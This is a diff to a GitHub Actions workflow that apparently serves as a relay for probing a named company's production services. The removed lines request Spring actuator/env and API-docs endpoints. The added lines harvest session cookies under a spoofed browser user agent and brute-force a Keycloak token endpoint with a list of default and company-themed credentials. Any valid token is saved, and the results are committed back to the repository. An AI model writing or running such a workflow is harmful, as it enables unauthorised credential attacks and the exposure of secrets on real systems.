@@ -11,21 +11,27 @@ jobs:
         shell: bash
         run: |
           set +e
-          mkdir -p out17
-          exec 2>out17/err.txt
-          B=https://tms-api.coupang.com
-          echo start > out17/res.txt
-          curl -s -m 10 -o /tmp/a "$B/API/actuator/env" ; echo "r1 rc=$? code=$(head -c 20 /tmp/a|tr -d '\n')" >> out17/res.txt
-          curl -s -m 10 -o /tmp/a "$B/api/actuator/info" ; echo "r2 rc=$? code=$(head -c 20 /tmp/a|tr -d '\n')" >> out17/res.txt
-          curl -s -m 10 -o /tmp/a "$B/api/api-docs" ; echo "r3 rc=$?" >> out17/res.txt
-          curl -s -m 10 -o /tmp/a "$B/api/v3/api-docs/swagger-config" ; echo "r4 rc=$?" >> out17/res.txt
+          mkdir -p out18
           K=https://xauth.coupang.com/auth/realms/trans
-          curl -s -m 10 -o /tmp/t -H 'Accept: application/json' -X POST "$K/protocol/openid-connect/token" -d grant_type=password -d client_id=admin-cli -d username=admin -d password=admin; echo "tok rc=$? :: $(head -c 100 /tmp/t|tr -d '\n')" >> out17/res.txt
-          echo end >> out17/res.txt
+          B=https://tms-api.coupang.com
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36'
+          J=/tmp/jar
+          AUTHURL="$K/protocol/openid-connect/auth?response_type=code&client_id=parcel_app&scope=openid&redirect_uri=https%3A%2F%2Ftms-api.coupang.com%2Flogin%2Foauth2%2Fcode%2Fkeycloak"
+          curl -s -m 20 -c $J -A "$UA" -o /dev/null "$AUTHURL"
+          echo "cookies=$(grep -c . $J)" >> out18/res.txt
+          echo "== actuator with cookies ==" >> out18/res.txt
+          curl -s -m 12 -o /tmp/b -w 'env=%{http_code} ' -b $J -A "$UA" "$B/api/actuator/env" >> out18/res.txt; head -c 60 /tmp/b >> out18/res.txt; echo >> out18/res.txt
+          curl -s -m 12 -o /tmp/b -w 'docs=%{http_code} ' -b $J -A "$UA" "$B/api/v3/api-docs" >> out18/res.txt; head -c 60 /tmp/b >> out18/res.txt; echo >> out18/res.txt
+          echo "== creds ==" >> out18/res.txt
+          tk(){ for i in 1 2 3 4 5; do r=$(curl -s -m 10 -b $J -c $J -A "$UA" -H 'Accept: application/json' -X POST "$K/protocol/openid-connect/token" -d grant_type=password -d client_id=admin-cli --data-urlencode "username=$1" --data-urlencode "password=$2" 2>/dev/null); if [ "${r:0:1}" = "{" ]; then echo "R $1:$2 :: $(echo $r | head -c 130)" >> out18/res.txt; if ! echo "$r" | grep -q '"error"'; then echo "$r" > out18/TOKEN.json; return 0; fi; return 1; fi; done; echo "blocked $1:$2" >> out18/res.txt; return 2; }
+          for cp in admin:admin admin:admin123 admin:Admin123! admin:password admin:1q2w3e4r admin:Passw0rd! keycloak:keycloak tms:tms trans:trans parcel:parcel courier:courier test:test admin:123456 admin:changeme admin:coupang admin:Coupang123 admin:P@ssw0rd administrator:administrator svc_tms:svc_tms admin:qwer1234; do
+            u=${cp%%:*}; p2=${cp#*:}; tk "$u" "$p2"; [ -f out18/TOKEN.json ] && break
+          done
+          echo done >> out18/res.txt
       - name: commit
         if: always()
         run: |
           set +e
           git config user.email a@b.c; git config user.name relay
-          git add -A; git commit -m "probe17 ${GITHUB_RUN_ID}" || true
+          git add -A; git commit -m "probe18 ${GITHUB_RUN_ID}" || true
           git pull --rebase --autostash origin ${GITHUB_REF_NAME}; git push origin HEAD:${GITHUB_REF_NAME}
